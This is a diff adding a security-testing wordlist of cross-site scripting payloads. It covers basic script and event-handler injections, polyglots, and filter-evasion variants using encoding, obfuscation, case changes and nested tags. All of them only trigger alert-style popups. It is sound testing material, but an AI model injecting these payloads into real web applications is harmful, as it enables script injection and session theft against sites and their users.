@@ -1,0 +1,104 @@
+# Standard XSS Payloads for Security Testing
+# Use only on authorized systems
+
+# Basic Alert Payloads
+<script>alert('XSS')</script>
+<script>alert(1)</script>
+<script>alert(document.domain)</script>
+<script>alert(document.cookie)</script>
+
+# IMG Tag Payloads
+<img src=x onerror=alert('XSS')>
+<img src=x onerror=alert(1)>
+<img src=javascript:alert('XSS')>
+<img/src="x"/onerror=alert('XSS')>
+<img src=x:alert(1) onerror=eval(src)>
+
+# SVG Payloads
+<svg/onload=alert('XSS')>
+<svg onload=alert(1)>
+<svg><script>alert('XSS')</script></svg>
+<svg/onload=alert(document.domain)>
+
+# Body Tag Payloads
+<body onload=alert('XSS')>
+<body onload=alert(1)>
+<body/onload=alert('XSS')>
+
+# Input Payloads
+<input onfocus=alert('XSS') autofocus>
+<input onblur=alert('XSS') autofocus><input autofocus>
+<input type="text" value="XSS" onfocus="alert('XSS')" autofocus>
+
+# iFrame Payloads
+<iframe src=javascript:alert('XSS')>
+<iframe onload=alert('XSS')>
+<iframe src="data:text/html,<script>alert('XSS')</script>">
+
+# Event Handler Payloads
+<div onmouseover=alert('XSS')>test</div>
+<div onclick=alert('XSS')>click</div>
+<a href=# onclick=alert('XSS')>click</a>
+<button onclick=alert('XSS')>click</button>
+
+# JavaScript Protocol
+<a href=javascript:alert('XSS')>click</a>
+<form action=javascript:alert('XSS')><button>click</button></form>
+<object data=javascript:alert('XSS')>
+
+# Template Literals
+<script>alert`XSS`</script>
+<script>alert`${1}`</script>
+
+# Polyglot Payloads
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */onerror=alert('XSS') )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert('XSS')//>\x3e
+'">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)>
+javascript:"/*'/*`/*--></noscript></title></textarea></style></template></noembed></script><html \" onmouseover=/*&lt;svg/*/onload=alert()//>
+
+# Short Payloads
+<script>alert(1)</script>
+<svg onload=alert(1)>
+<img src=x onerror=alert(1)>
+'><script>alert(1)</script>
+"><script>alert(1)</script>
+
+# HTML5 Payloads
+<video src=x onerror=alert('XSS')>
+<audio src=x onerror=alert('XSS')>
+<details open ontoggle=alert('XSS')>
+<marquee onstart=alert('XSS')>
+
+# Obfuscated Payloads
+<script>eval(atob('YWxlcnQoJ1hTUycp'))</script>
+<script>eval(String.fromCharCode(97,108,101,114,116,40,39,88,83,83,39,41))</script>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+
+# Double Encoding
+%3Cscript%3Ealert('XSS')%3C/script%3E
+%253Cscript%253Ealert('XSS')%253C/script%253E
+
+# Unicode
+<script>\u0061\u006C\u0065\u0072\u0074('XSS')</script>
+<img src=x onerror=\u0061\u006C\u0065\u0072\u0074(1)>
+
+# Case Variations
+<ScRiPt>alert('XSS')</ScRiPt>
+<SCRIPT>alert('XSS')</SCRIPT>
+<img SRC=x onerror=alert('XSS')>
+
+# Null Byte
+<script>alert('XSS')%00</script>
+<img src=x%00 onerror=alert('XSS')>
+
+# Tab and Newline
+<img%09src=x%09onerror=alert('XSS')>
+<img%0Asrc=x%0Aonerror=alert('XSS')>
+<img%0Dsrc=x%0Donerror=alert('XSS')>
+
+# Comment Breaks
+<!--><script>alert('XSS')</script>-->
+<!--><img src=x onerror=alert('XSS')>-->
+
+# Nested Payloads
+<<script>script>alert('XSS')<</script>/script>
+<scr<script>ipt>alert('XSS')</scr</script>ipt>
